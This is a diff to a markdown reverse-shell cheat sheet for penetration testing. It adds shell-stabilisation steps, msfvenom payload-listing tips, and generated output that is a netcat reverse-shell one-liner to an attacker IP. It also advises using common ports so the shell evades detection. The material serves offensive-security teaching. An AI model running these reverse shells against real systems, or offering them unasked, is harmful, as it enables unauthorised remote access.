@@ -2,7 +2,7 @@
 
 Starting list sourced from: http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 
-When doing any reverse shell, like all other "suspicious" activities, these needs to be as less than suspicious as possible. For this, on your target machine, your reverse shell connection should go out on a common well know port. For instance, if your target machine spawn out a connection on port `1234` will be very fast caught.
+When doing any reverse shell, like all other "suspicious" activities, these needs to be as less than suspicious as possible. For this, on your target machine, your reverse shell connection should go out on a common well-known port. For instance, if your target machine spawn out a connection on port `1234` will be very fast caught.
 
 If you’re lucky enough to find a command execution vulnerability during a penetration test, pretty soon afterwards you’ll probably want an interactive shell.
 
@@ -10,7 +10,7 @@ If it’s not possible to add a new account / SSH key / .rhosts file and just lo
 
 Your options for creating a reverse shell are limited by the scripting languages installed on the target system – though you could probably upload a binary program too if you’re suitably well prepared.
 
-The examples shown are tailored to Unix-like systems.  Some of the examples below should also work on Windows if you use substitute “/bin/sh -i” with “cmd.exe”.
+The examples shown are tailored to Unix-like systems. Some of the examples below should also work on Windows if you use substitute “/bin/sh -i” with “cmd.exe”.
 
 Each of the methods below is aimed to be a one-liner that you can copy/paste.  As such they’re quite short lines, but not very readable.
 
@@ -76,9 +76,9 @@ In the most basic form, `NetCat` and `Socat` can make easily reverse shells. `Ne
 
 ## Types of Shells
 
-At a high level, we are interested in two kinds of shell when it comes to exploiting a target: Reverse shells, and bind shells.
+At a high level, we are interested in two kinds of shell when it comes to exploiting a target: `reverse` shells, and `bind` shells.
 
-As a general rule, reverse shells are easier to execute and debug, however, we will cover both examples below. Don't worry too much about the syntax here: we will be looking at it in upcoming tasks. Instead notice the difference between reverse and bind shells in the following simulations.
+As a general rule, `reverse` shells are easier to execute and debug, however, we will cover both examples below. Don't worry too much about the syntax here: we will be looking at it in upcoming tasks. Instead, notice the difference between reverse and bind shells in the following simulations.
 
 ### Bind Shells Explained
 
@@ -229,9 +229,17 @@ The first technique we'll be discussing is applicable only to Linux boxes, as th
 
 This has to be applied on the NetCat listener, the attackers box.
 
-1. The first thing to do is use `python -c 'import pty;pty.spawn("/bin/bash")'`, which uses Python to spawn a better featured bash shell; note that some targets may need the version of Python specified. If this is the case, replace `python` with `python2` or `python3` as required. At this point our shell will look a bit prettier, but we still won't be able to use tab autocomplete or the arrow keys, and Ctrl + C will still kill the shell.
-2. Step two is: export `TERM=xterm` -- this will give us access to term commands such as `clear`.
-3. Finally (and most importantly) we will background the shell using `Ctrl + Z`. Back in our own terminal we use `stty raw -echo; fg`. This does two things: first, it turns off our own terminal echo (which gives us access to tab autocompletes, the arrow keys, and `Ctrl + C` to kill processes). It then foregrounds the shell, thus completing the process.
+1. The first thing to do is use `python -c 'import pty;pty.spawn("/bin/bash")'`, which uses `Python` to spawn a better featured `bash` shell; **note that some targets may need the version of Python specified**. If this is the case, replace `python` with `python2` or `python3` as required. At this point our shell will look a bit prettier, but we still won't be able to use tab autocomplete or the arrow keys, and `Ctrl + C` will still kill the shell.
+2. Step two is: `export TERM=xterm-256color`. Tthis will give us access to term commands such as `clear`.
+3. Finally (and most importantly) we will background the shell using `Ctrl + Z`.
+4. Back in our own terminal we use `stty raw -echo; fg`. This does two things: first, it turns off our own terminal echo (which gives us access to tab autocompletes, the arrow keys, and `Ctrl + C` to kill processes). It then foregrounds the shell, thus completing the process.
+
+**To resume:**
+
+1. `python -c 'import pty;pty.spawn("/bin/bash")'`
+2. `export TERM=xterm-256color`
+3. `Ctrl + Z`
+4. `stty raw -echo; fg`
 
 So now we have a full shell experience. Copy & paste, arrow keys, history, `CTRL + C` etc. all works like we are used to be.
 
@@ -522,7 +530,7 @@ You can also create your reverse shell with the tool `weevely`.
 
 Part of the Metasploit framework, `msfvenom` is used to generate code for primarily reverse and bind shells. It is used extensively in lower-level exploit development to generate hexadecimal shellcode when developing something like a Buffer Overflow exploit; however, it can also be used to generate payloads in various formats (e.g. `.exe`, `.aspx`, `.war`, `.py`). It's this latter function that we will be making use of in this room. There is more to teach about `msfvenom` than could ever be fit into a single room, let alone a single task, so the following information will be a brief introduction to the concepts that will prove useful for this room.
 
-The standard syntax for msfvenom is as follows:
+The standard syntax for `msfvenom` is as follows:
 
 ```commandline
 msfvenom -p <PAYLOAD> <OPTIONS>
@@ -549,13 +557,26 @@ List all payloads available:
 msfvenom --list payloads
 ```
 
-_This is a huge list, so you probably want to grep on this._
+_This is a huge list, so you probably want to grep on this. For example `msfvenom -l payloads | grep "cmd/unix" | awk '{ print $1 }'`_
 
 For linux on a 64bit for example: 
 
 ```commandline
 msfvenon -p linux/x64/meterpreter/reverse_tcp -f elf -o shell LHOST=10.10.10.5 LPORt=443
 ```
+
+Another example is by listing and finding the correct payload to our needs to created our custom bind/reverse shell with: `msfvenom -l payloads | grep "cmd/unix" | awk '{ print $1 }'`. Remove the `awk` part if you want a description of the bind/reverse shell.
+
+Then us `msfvenom` and it will print out the command you can use to make your bind/reverse shell: 
+
+````commandline
+$ msfvenom -p cmd/unix/reverse_netcat LHOST=10.8.208.30 LPORT=6666
+[-] No platform was selected, choosing Msf::Module::Platform::Unix from the payload
+[-] No arch selected, selecting arch: cmd from the payload
+No encoder specified, outputting raw payload
+Payload size: 93 bytes
+mkfifo /tmp/wdxlk; nc 10.8.208.30 6666 0</tmp/wdxlk | /bin/sh >/tmp/wdxlk 2>&1; rm /tmp/wdxlk
+````
 
 ### Staged vs Stageless
 
@@ -823,8 +844,9 @@ ssh -NR 3333:localhost:22 user@yourhost
 
 ## See also
 
-* [Payloads all the Things](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-* <https://www.revshells.com> - Create your reverse shell with this web tool / interface.
-* [Web Reverse Shell](web-reverse-shell)
-* [Swissky Bind Shells Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Bind%20Shell%20Cheatsheet.md)
-* [PayloadAllThings PowerSheel Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#powershell)
+- [Payloads all the Things](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- <https://www.revshells.com> - Create your reverse shell with this web tool / interface.
+- [Web Reverse Shell](web-reverse-shell)
+- [Swissky Bind Shells Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Bind%20Shell%20Cheatsheet.md)
+- [PayloadAllThings PowerSheel Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#powershell)
+- <http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet>
